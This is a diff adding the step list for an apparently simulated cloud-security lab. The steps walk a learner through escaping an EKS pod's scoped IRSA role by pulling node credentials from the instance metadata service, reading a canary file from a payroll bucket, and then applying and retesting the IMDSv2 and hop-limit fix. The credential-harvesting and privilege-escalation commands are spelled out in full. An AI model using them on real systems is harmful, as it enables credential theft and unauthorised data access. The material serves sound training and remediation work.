@@ -1,0 +1,41 @@
+[
+  {
+    "title": "This lab is a simulated terminal",
+    "explain": "No cluster or AWS account is needed, and kubectl is not available: the terminal in the lab pane answers a fixed set of commands. Type each command below **exactly**, one line at a time; a variation it does not know gets no useful answer."
+  },
+  {
+    "title": "Who is the pod in AWS?",
+    "cmd": "env | grep AWS\naws sts get-caller-identity",
+    "explain": "IRSA variables (`AWS_ROLE_ARN`, `AWS_WEB_IDENTITY_TOKEN_FILE`) and the role `report-gen-irsa`. The SDK picks these up first."
+  },
+  {
+    "title": "What the pod's own role can reach",
+    "cmd": "aws s3 ls\naws s3 ls s3://examplecorp-prod-reports/\naws s3 ls s3://examplecorp-prod-payroll/",
+    "explain": "`AccessDenied` for listing buckets and for payroll, but the reports bucket works: IRSA itself is well scoped. The weakness is elsewhere."
+  },
+  {
+    "title": "Ask the node's metadata service",
+    "cmd": "curl http://169.254.169.254/latest/meta-data/iam/security-credentials/\ncurl -s -m 5 -X PUT \"http://169.254.169.254/latest/api/token\" -H \"X-aws-ec2-metadata-token-ttl-seconds: 21600\"",
+    "explain": "IMDSv1 answers with the node role name `eksctl-prod-eks-nodegroup-ng-legacy-NodeInstanceRole-...`, and even IMDSv2 hands the pod a token because the hop limit is 2."
+  },
+  {
+    "title": "Become the node",
+    "cmd": "env -u AWS_ROLE_ARN -u AWS_WEB_IDENTITY_TOKEN_FILE aws sts get-caller-identity\nenv -u AWS_ROLE_ARN -u AWS_WEB_IDENTITY_TOKEN_FILE aws s3 ls",
+    "explain": "Hiding the IRSA variables makes the CLI fall back to instance metadata: you are now the node role, which lists every bucket including `examplecorp-prod-payroll`."
+  },
+  {
+    "title": "Read the canary file",
+    "cmd": "env -u AWS_ROLE_ARN -u AWS_WEB_IDENTITY_TOKEN_FILE aws s3 ls s3://examplecorp-prod-payroll/exports/\nenv -u AWS_ROLE_ARN -u AWS_WEB_IDENTITY_TOKEN_FILE aws s3 cp s3://examplecorp-prod-payroll/exports/ACCESS-CHECK.txt -",
+    "explain": "The third line of `ACCESS-CHECK.txt` is the CSL{...} value: submit it. Do not drop the trailing `-` (it means “print to the terminal”) and keep both `-u` options."
+  },
+  {
+    "title": "Apply the client's fix",
+    "cmd": "aws ec2 modify-instance-metadata-options --instance-id i-0a1b2c3d4e5f67890 --http-tokens required --http-put-response-hop-limit 1 --profile client-admin",
+    "explain": "You switch hats to the client's admin: IMDSv2 required and hop limit 1. In production this belongs in the node group's launch template, followed by a node roll."
+  },
+  {
+    "title": "Retest",
+    "cmd": "curl http://169.254.169.254/latest/meta-data/\ncurl -s -m 5 -X PUT \"http://169.254.169.254/latest/api/token\" -H \"X-aws-ec2-metadata-token-ttl-seconds: 21600\"\nenv -u AWS_ROLE_ARN -u AWS_WEB_IDENTITY_TOKEN_FILE aws sts get-caller-identity",
+    "explain": "Now `401 - Unauthorized`, a timeout (exit 28) and `Unable to locate credentials`. Note for the report: a token or keys obtained before the fix keep working until they expire, so also revoke the node role's active sessions."
+  }
+]
